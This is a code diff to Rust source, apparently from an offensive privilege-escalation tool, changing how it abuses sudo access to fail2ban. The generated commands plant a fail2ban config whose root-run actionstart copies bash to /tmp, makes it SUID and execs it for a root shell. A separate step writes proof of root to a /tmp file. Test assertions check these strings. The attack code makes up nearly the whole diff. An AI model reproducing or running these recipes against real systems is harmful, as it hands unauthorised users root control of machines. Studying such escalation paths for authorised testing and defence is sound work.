@@ -222,18 +222,19 @@ fn sudo_recipe(bin: &str, path: &str) -> Option<(String, Option<String>)> {
                      printf '[Definition]\\n' > $d/filter.d/conchpwn.conf; "
                 )
             };
-            // Truncate any previous proof in place (root-owned 666 files cannot be unlinked by
-            // the user from sticky /tmp); actionstart rewrites it as root.
+            // The proof file is removed and re-created by root inside actionstart: with
+            // fs.protected_regular (default on Ubuntu/Debian) root cannot overwrite a file the
+            // user created in sticky /tmp. The user only clears a previous (user-owned) copy.
             let verify = format!(
-                "{}: > /tmp/.conch-f2b-proof 2>/dev/null; {p} -c $d/ -v restart >/dev/null 2>&1; i=0; while [ ! -s /tmp/.conch-f2b-proof ] && [ $i -lt 40 ]; do sleep 0.1; i=$((i+1)); done; cat /tmp/.conch-f2b-proof 2>/dev/null",
-                conf("id > /tmp/.conch-f2b-proof 2>&1; chmod 666 /tmp/.conch-f2b-proof")
+                "{}rm -f /tmp/.conch-f2b-proof 2>/dev/null; {p} -c $d/ -v restart >/dev/null 2>&1; i=0; while [ ! -s /tmp/.conch-f2b-proof ] && [ $i -lt 40 ]; do sleep 0.1; i=$((i+1)); done; cat /tmp/.conch-f2b-proof 2>/dev/null",
+                conf("rm -f /tmp/.conch-f2b-proof; id > /tmp/.conch-f2b-proof 2>&1; chmod 666 /tmp/.conch-f2b-proof")
             );
             // actionstart builds the SUID shell under a temp name and renames it into place, so a
             // root-owned /tmp/.conch-rootsh left by an earlier run is replaced atomically (no
             // "Text file busy" when the old copy is being executed, no sticky-/tmp unlink problem).
             let rootify = format!(
                 "{}{p} -c $d/ -v restart >/dev/null 2>&1; i=0; while [ ! -u /tmp/.conch-rootsh ] && [ $i -lt 60 ]; do sleep 0.1; i=$((i+1)); done; if [ -u /tmp/.conch-rootsh ]; then exec /tmp/.conch-rootsh -p; fi",
-                conf("cp /bin/bash /tmp/.conch-rootsh.new 2>/dev/null || cp /bin/sh /tmp/.conch-rootsh.new; chmod 4755 /tmp/.conch-rootsh.new; mv -f /tmp/.conch-rootsh.new /tmp/.conch-rootsh")
+                conf("rm -f /tmp/.conch-rootsh.new; cp /bin/bash /tmp/.conch-rootsh.new 2>/dev/null || cp /bin/sh /tmp/.conch-rootsh.new; chmod 4755 /tmp/.conch-rootsh.new; mv -f /tmp/.conch-rootsh.new /tmp/.conch-rootsh")
             );
             Some((verify, Some(rootify)))
         }
@@ -1077,8 +1078,9 @@ mod tests {
             ex.verify
         );
         assert!(
-            ex.verify
-                .contains("actionstart = /bin/sh -c \"id > /tmp/.conch-f2b-proof"),
+            ex.verify.contains(
+                "actionstart = /bin/sh -c \"rm -f /tmp/.conch-f2b-proof; id > /tmp/.conch-f2b-proof"
+            ),
             "{}",
             ex.verify
         );
@@ -1088,7 +1090,8 @@ mod tests {
             ex.verify
         );
         assert!(
-            ex.verify.contains(": > /tmp/.conch-f2b-proof 2>/dev/null"),
+            ex.verify
+                .contains("rm -f /tmp/.conch-f2b-proof 2>/dev/null"),
             "{}",
             ex.verify
         );
